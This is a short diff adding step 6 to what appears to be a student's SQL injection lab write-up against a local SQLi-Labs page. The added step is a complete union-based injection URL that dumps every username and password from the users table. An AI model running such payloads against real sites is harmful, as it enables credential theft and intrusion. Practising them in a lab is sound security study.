@@ -98,3 +98,9 @@ Reload privileges: Y
 
 
 6.  A union that dumps all the usernames and passwords
+
+**127.0.0.1:8090/Less-1?id=-1' union all select 1, 'sec335', GROUP_CONCAT(username,' - ',password SEPARATOR':') FROM users--+**
+
+
+<img width="1025" height="553" alt="image" src="https://github.com/user-attachments/assets/2f47c83c-68b9-4ae3-bb3a-7ee2e19870a1" />
+
